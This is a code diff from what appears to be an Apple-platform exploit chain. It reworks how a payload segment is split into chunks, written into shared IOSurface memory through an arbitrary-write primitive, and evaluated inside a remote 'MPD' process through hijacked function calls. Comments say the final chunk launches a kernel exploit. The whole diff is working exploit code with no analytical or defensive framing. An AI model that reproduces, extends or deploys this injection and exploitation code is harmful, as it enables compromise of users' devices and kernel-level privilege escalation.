@@ -8155,12 +8155,38 @@
       LOG("[MPD] SEG-EVAL: segment 1 OK");
     }
 
-    // Segment 2: entry point + catch/finally + exit — nowait + poll (long-running exploit)
+    // Segment 2: split into ~200KB chunks to avoid fcall timeout on CFString creation
     if (seg2 != null) {
-      LOG(`[MPD] Evaluating segment 2 (${seg2.length} chars, nowait + poll)...`);
-      // Write segment 2 to IOSurface
+      let MAX_SEG2_CHUNK = 200000; // 200KB per chunk
+      let seg2_chunks = [];
+      let pos = 0;
+      while (pos < seg2.length) {
+        let end = Math.min(pos + MAX_SEG2_CHUNK, seg2.length);
+        // Try to split at a newline to avoid breaking syntax
+        if (end < seg2.length) {
+          let nl = seg2.lastIndexOf('\n', end);
+          if (nl > pos + MAX_SEG2_CHUNK / 2) end = nl + 1;
+        }
+        seg2_chunks.push(seg2.substring(pos, end));
+        pos = end;
+      }
+      LOG(`[MPD] seg2 split into ${seg2_chunks.length} chunks: ${seg2_chunks.map(c => (c.length/1024).toFixed(0) + 'KB').join(', ')}`);
+
+      // Evaluate all chunks except the last synchronously
+      for (let i = 0; i < seg2_chunks.length - 1; i++) {
+        let ok = eval_code_on_mpd(seg2_chunks[i], `seg2_${i}`, eval_base);
+        if (!ok) {
+          LOG(`[MPD] SEG-EVAL: seg2_${i} FAILED, aborting`);
+          break;
+        }
+        LOG(`[MPD] SEG-EVAL: seg2_${i} OK`);
+      }
+
+      // Last chunk: nowait + poll (contains start() → kernel exploit)
+      let last_chunk = seg2_chunks[seg2_chunks.length - 1];
+      LOG(`[MPD] Evaluating seg2 last chunk (${last_chunk.length} chars, nowait + poll)...`);
       let te = new TextEncoder();
-      let code_bytes = te.encode(seg2);
+      let code_bytes = te.encode(last_chunk);
       let code_len = BigInt(code_bytes.length);
       let code_offset = eval_base;
       let write_offset = 0;
@@ -8172,14 +8198,12 @@
       }
       uwrite8(surface_address + code_offset + code_len, 0n);
       let code_remote_addr = surface_address_remote + code_offset;
-      let seg2_cfstr = mpd_fcall(CFSTRINGCREATEWITHBYTES, kCFAllocatorDefault, code_remote_addr, code_len, kCFStringEncodingUTF8, 0n);
-      let cfstr_len = mpd_fcall(CFSTRINGGETLENGTH, seg2_cfstr);
-      LOG(`[MPD] seg2 CFString: ${seg2_cfstr.hex()} len=${cfstr_len}`);
+      let last_cfstr = mpd_fcall(CFSTRINGCREATEWITHBYTES, kCFAllocatorDefault, code_remote_addr, code_len, kCFStringEncodingUTF8, 0n);
+      let cfstr_len = mpd_fcall(CFSTRINGGETLENGTH, last_cfstr);
+      LOG(`[MPD] seg2 last chunk CFString: ${last_cfstr.hex()} len=${cfstr_len}`);
 
-      // Use nowait for segment 2 (contains start() → kernel exploit → long-running)
-      mpd_evaluateScript_nowait(ctx, seg2_cfstr);
+      mpd_evaluateScript_nowait(ctx, last_cfstr);
 
-      // Check for exception after a short delay
       usleep(500000n); // 500ms
       let exception_val = mpd_objectForKeyedSubscript(ctx, "exception");
       LOG(`[MPD] seg2 exception check: ${exception_val.hex()}`);
@@ -8188,7 +8212,6 @@
         LOG(`[MPD] seg2 exception toString ptr: ${exception_str_val.hex()}`);
         let exception_name = mpd_objectForKeyedSubscript(ctx, "exception.constructor.name");
         LOG(`[MPD] seg2 exception type ptr: ${exception_name.hex()}`);
-        // Log raw pointer values for diagnosis — don't dereference
         LOG(`[MPD] seg2 exception raw: val=${exception_val} str=${exception_str_val} type=${exception_name}`);
       }
     }
